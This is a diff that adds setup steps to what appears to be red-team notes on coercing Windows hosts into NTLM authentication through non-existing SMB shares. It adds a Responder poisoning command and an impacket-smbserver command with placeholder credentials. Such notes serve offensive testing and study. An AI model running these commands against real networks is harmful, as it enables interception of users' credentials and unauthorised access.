@@ -10,3 +10,12 @@ Requirements:
 * Trying to access a non-existing SMB share from a browser (such as Edge), or trying to load a non-existing SMB resource from a web page rendered by a browser.
 * Searching for a non-existing SMB share in the "map network drive" browsing window.
 * Searching for a non-existing SMB share from the "add network location" window.
+
+1. Start Responder with SMB OFF
+```bash
+sudo responder -I eth0 
+```
+2. Prepare SMB server with !! username and password
+```bash
+sudo impacket-smbserver synacktiv . -smb2support -username somename -password anything 
+```
